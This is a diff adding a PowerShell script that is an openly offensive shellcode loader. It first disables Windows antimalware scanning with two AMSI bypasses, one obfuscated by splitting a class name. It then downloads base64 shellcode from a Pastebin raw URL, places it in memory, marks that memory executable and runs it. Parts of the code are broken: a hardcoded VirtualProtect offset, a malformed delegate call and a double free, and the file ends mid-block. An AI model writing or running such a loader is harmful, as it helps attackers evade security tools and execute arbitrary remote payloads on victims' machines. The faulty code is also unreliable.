@@ -1,0 +1,53 @@
+powershell 
+# AMSI Bypass - Multiple techniques for redundancy
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+
+# Alternative AMSI bypass using reflection
+$w = 'System.Management.Automation.A';$c = 'si';$m = 'Utils'
+$u = $w + $c + $m
+[Ref].Assembly.GetType($u).GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+
+# Pastebin URL with raw content (replace with your actual Pastebin ID)
+$pastebinUrl = "https://pastebin.com/raw/tyV7Y9T7"
+
+# Download base64 content from Pastebin and execute
+try {
+    # Download the base64 string from Pastebin
+    $webClient = New-Object System.Net.WebClient
+    $b64Shellcode = $webClient.DownloadString($pastebinUrl)
+    $webClient.Dispose()
+    
+    # Clean and decode the base64 string
+    $b64Shellcode = $b64Shellcode.Trim() -replace "`n|`r", ""
+    $shellcodeBytes = [System.Convert]::FromBase64String($b64Shellcode)
+    
+    # Memory allocation
+    $mem = [System.Runtime.InteropServices.Marshal]::AllocHGlobal($shellcodeBytes.Length)
+    
+    # Copy shellcode to memory
+    [System.Runtime.InteropServices.Marshal]::Copy($shellcodeBytes, 0, $mem, $shellcodeBytes.Length)
+    
+    # Mark memory as executable (optional but recommended)
+    $oldProtection = 0
+    $VirtualProtect = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
+        (Get-Process -Id $PID).Modules[0].BaseAddress + 0x18A0B0,  # VirtualProtect address
+        [Microsoft.Win32.UnsafeNativeMethods]::GetDelegateForFunctionPointer
+    )
+    $VirtualProtect.Invoke($mem, [UIntPtr]$shellcodeBytes.Length, 0x40, [Ref]$oldProtection)
+    
+    # Create delegate and execute
+    $exec = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($mem, [Action])
+    $exec.Invoke()
+    
+} catch {
+    # Clean up on failure
+    if ($mem) {
+        [System.Runtime.InteropServices.Marshal]::FreeHGlobal($mem)
+    }
+    Write-Error "Execution failed: $($_.Exception.Message)"
+    exit 1
+} finally {
+    # Additional cleanup
+    if ($mem) {
+        [System.Runtime.InteropServices.Marshal]::FreeHGlobal($mem)
+}
